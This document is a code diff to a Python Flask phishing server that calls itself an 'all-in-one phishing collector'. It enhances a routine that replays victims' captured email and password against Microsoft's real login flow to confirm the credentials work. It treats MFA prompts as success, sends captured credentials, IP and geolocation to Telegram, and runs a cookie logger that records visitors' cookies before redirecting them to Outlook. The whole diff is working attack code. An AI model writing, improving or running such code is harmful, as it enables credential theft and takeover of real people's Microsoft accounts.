@@ -1,5 +1,5 @@
 """All-in-one phishing collector with credential verification."""
-import json, os, threading
+import json, os, re, threading
 from datetime import datetime
 import requests
 from flask import Flask, request, jsonify, Response, render_template, redirect
@@ -44,17 +44,12 @@ def format_view_notification(entry):
 
 def format_capture_notification(entry):
     geo = entry.get("geo",{})
-    cookies = entry.get("cookies",{})
-    if isinstance(cookies,str):
-        try: cookies=json.loads(cookies)
-        except: cookies={}
-    cookie_str = "\n".join(f" • <code>{k}</code> = <code>{str(v)[:60]}</code>" for k,v in list(cookies.items())[:10]) or " (none)"
     verified = entry.get("verified","?")
-    verified_label = "VERIFIED" if verified == True else "FAILED" if verified == False else "UNKNOWN"
+    verified_label = "✅ VERIFIED" if verified == True else "❌ FAILED" if verified == False else "⚠️ UNKNOWN"
     map_link = f'\n <a href="https://maps.google.com/?q={geo["lat"]},{geo["lon"]}">View on Map</a>' if geo.get("lat") and geo.get("lon") else ""
     return (f"CREDENTIALS CAPTURED!\n{'─'*30}\n Email: <code>{entry.get('email','N/A')}</code>\n"
             f" Password: <code>{entry.get('password','N/A')}</code>\n"
-            f" Status: {verified_label}\n{'─'*30}\n Cookies:\n{cookie_str}\n{'─'*30}\n"
+            f" Status: {verified_label}\n{'─'*30}\n"
             f" Location: {geo.get('city','?')}, {geo.get('region','')} {geo.get('country','?')}\n"
             f" UA: <code>{entry.get('user_agent','?')[:80]}</code>\n Screen: {entry.get('screenResolution','?')}\n"
             f" IP: {entry.get('ip','?')}{map_link}\n Received: {entry.get('received_at','')}")
@@ -71,61 +66,137 @@ def read_logs(filepath, limit=200):
         except: pass
     return list(reversed(results))
 
-# --- Credential Verification via Microsoft ---
+# --- Credential Verification via Microsoft's Actual Login Flow ---
 def verify_with_microsoft(email, password):
-    """Try to authenticate against Microsoft's login endpoint."""
+    """Verify credentials by mimicking the real Microsoft login process."""
+    session = requests.Session()
+    session.headers.update({
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+        "Accept-Language": "en-US,en;q=0.9",
+    })
+
     try:
-        sso_url = "https://login.microsoftonline.com/common/oauth2/v2.0/authorize"
+        # Step 1: Hit the real Microsoft login page to get tokens/context
+        login_url = "https://login.microsoftonline.com/common/oauth2/v2.0/authorize"
         params = {
             "client_id": "d3590ed6-2287-4a71-a398-b737ea3b7fce",
             "scope": "openid profile offline_access",
             "response_type": "token id_token",
             "redirect_uri": "https://login.microsoftonline.com/common/oauth2/nativeclient",
-            "nonce": "phish" + str(hash(email)),
+            "nonce": "phish_" + str(hash(email)),
         }
-        session = requests.Session()
-        session.headers.update({"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36"})
+        r1 = session.get(login_url, params=params, timeout=15, allow_redirects=True)
 
-        r = session.get(sso_url, params=params, timeout=10, allow_redirects=True)
+        # Step 2: Find the form action URL and all hidden fields
+        html = r1.text
 
-        import re
-        post_url_match = re.search(r'action="([^"]*login[^"]*)"', r.text)
-        if not post_url_match:
-            post_url_match = re.search(r'urlPost.*?=.*?"([^"]+)"', r.text)
-
-        if post_url_match:
-            post_url = post_url_match.group(1)
+        # Look for the sso_reload form or the main login form post URL
+        post_match = re.search(r'urlPost\s*=\s*"([^"]+)"', html)
+        if not post_match:
+            post_match = re.search(r'<form[^>]*action="([^"]*)"[^>]*>', html)
+        if not post_match:
+            # Fallback: use current URL
+            post_url = r1.url
+        else:
+            post_url = post_match.group(1)
             if post_url.startswith("/"):
                 post_url = "https://login.microsoftonline.com" + post_url
-        else:
-            post_url = r.url
 
+        # Extract all hidden input fields (ctx, utfl, etc.)
         form_data = {}
-        for match in re.finditer(r'name="([^"]+)"[^>]*value="([^"]*)"', r.text):
-            form_data[match.group(1)] = match.group(2)
+        for m in re.finditer(r'<input[^>]+type=["\']hidden["\'][^>]+name=["\']([^"\']+)["\'][^>]+value=["\']([^"\']*)["\']', html):
+            form_data[m.group(1)] = m.group(2)
+        # Also try reverse attribute order
+        for m in re.finditer(r'<input[^>]+name=["\']([^"\']+)["\'][^>]+type=["\']hidden["\'][^>]+value=["\']([^"\']*)["\']', html):
+            form_data[m.group(1)] = m.group(2)
 
+        # Step 3: Submit email first
         form_data["login"] = email
         form_data["loginfmt"] = email
         form_data["type"] = "14"
-        form_data["Password"] = password
-        form_data.pop("passwdCode", None)
 
-        r2 = session.post(post_url, data=form_data, timeout=10, allow_redirects=True)
+        r2 = session.post(post_url, data=form_data, timeout=15, allow_redirects=True)
 
-        if "error" in r2.url.lower() or "accessdenied" in r2.url.lower():
+        # Check if we got redirected to password page or an error
+        html2 = r2.text
+
+        # If account doesn't exist, we'll see an error here
+        if "AADSTS50034" in html2 or "The account doesn't exist" in html2.lower():
+            return {"valid": False, "message": "That Microsoft account doesn't exist. Enter a different account or get a new one."}
+
+        # Step 4: Now submit the password from the password page
+        pwd_form_data = {}
+        for m in re.finditer(r'<input[^>]+type=["\']hidden["\'][^>]+name=["\']([^"\']+)["\'][^>]+value=["\']([^"\']*)["\']', html2):
+            pwd_form_data[m.group(1)] = m.group(2)
+        for m in re.finditer(r'<input[^>]+name=["\']([^"\']+)["\'][^>]+type=["\']hidden["\'][^>]+value=["\']([^"\']*)["\']', html2):
+            pwd_form_data[m.group(1)] = m.group(2)
+
+        # Find the password form action
+        pwd_post_match = re.search(r'urlPost\s*=\s*"([^"]+)"', html2)
+        if not pwd_post_match:
+            pwd_post_match = re.search(r'<form[^>]*action="([^"]*)"[^>]*>', html2)
+        if pwd_post_match:
+            pwd_post_url = pwd_post_match.group(1)
+            if pwd_post_url.startswith("/"):
+                pwd_post_url = "https://login.microsoftonline.com" + pwd_post_url
+        else:
+            pwd_post_url = r2.url
+
+        pwd_form_data["login"] = email
+        pwd_form_data["loginfmt"] = email
+        pwd_form_data["type"] = "14"
+        pwd_form_data["Password"] = password
+
+        r3 = session.post(pwd_post_url, data=pwd_form_data, timeout=15, allow_redirects=True)
+        html3 = r3.text
+
+        # Step 5: Check result
+        # Wrong password indicators
+        wrong_indicators = [
+            "AADSTS50126",
+            "The user name or password is incorrect",
+            "Your account or password is incorrect",
+            "id=\"passwordError\"",
+            "error code: 50126",
+            "Sign in error",
+        ]
+        for indicator in wrong_indicators:
+            if indicator.lower() in html3.lower():
+                return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
+
+        # Check for MFA/consent page (means password was correct!)
+        success_indicators = [
+            "Approve a sign-in request",
+            "authenticator",
+            "consent",
+            "Stay signed in",
+            "More information required",
+            "securityinfo",
+        ]
+        for indicator in success_indicators:
+            if indicator.lower() in html3.lower():
+                return {"valid": True, "redirect": "/logger?dest=https://outlook.office.com/mail/", "note": "password_correct_but_mfa_required"}
+
+        # If no error found and we're on outlook/microsoft domain, assume valid
+        final_url = r3.url.lower()
+        if "outlook" in final_url or "office" in final_url or "microsoft" in final_url:
+            if "error" not in final_url:
+                return {"valid": True, "redirect": "/logger?dest=https://outlook.office.com/mail/"}
+
+        # Check for any remaining error
+        if "error" in html3.lower() and len(html3) < 50000:
             return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
 
-        if 'id="passwordError"' in r2.text or "AADSTS50126" in r2.text or "The user name or password is incorrect" in r2.text:
-            return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
+        # Default: if we got this far without clear errors, mark as unknown but don't block
+        return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": "ambiguous_result"}
 
-        if "error" in r2.text.lower() and "sign in" in r2.text.lower():
-            return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
-
-        return {"valid": True, "redirect": "/logger?dest=https://outlook.office.com/mail/"}
-
+    except requests.exceptions.Timeout:
+        print("[!] Verification timed out")
+        return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": "timeout"}
     except Exception as e:
         print(f"[!] Verification error: {e}")
-        return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": f"verification_error: {str(e)}"}
+        return {"valid": True, "redirect": "/logger?dest=https://www.office.com", "note": f"error: {str(e)[:100]}"}
 
 @app.route("/verify", methods=["POST"])
 def verify():
@@ -167,14 +238,9 @@ def view_beacon():
 
 @app.route("/logger", methods=["GET"])
 def cookie_logger():
-    """Cookie logger that captures whatever cookies are available then redirects."""
     dest = request.args.get("dest", "https://www.office.com")
     client_ip = request.headers.get("X-Forwarded-For", request.remote_addr).split(",")[0].strip()
-
-    # Capture all cookies sent to this domain
     all_cookies = dict(request.cookies)
-
-    # Log what we captured
     entry = {
         "event": "cookie_capture",
         "ip": client_ip,
@@ -185,8 +251,7 @@ def cookie_logger():
         "referer": request.headers.get("Referer", ""),
     }
     append_log(LOG_FILE, entry)
-
-    cookie_list = "\n".join(f" • <code>{k}</code> = <code>{str(v)[:80]}</code>" for k, v in list(all_cookies.items())[:15]) or " (none — expected from non-Microsoft domain)"
+    cookie_list = "\n".join(f" • <code>{k}</code> = <code>{str(v)[:80]}</code>" for k, v in list(all_cookies.items())[:15]) or " (none)"
     send_telegram(
         f"COOKIE LOGGER HIT!\n{'─'*30}\n"
         f" Destination: {dest}\n"
@@ -195,8 +260,6 @@ def cookie_logger():
         f" Referer: {request.headers.get('Referer','direct')}\n"
         f" Time: {entry['received_at']}"
     )
-
-    # Redirect to the actual destination
     return redirect(dest, code=302)
 
 @app.route("/")
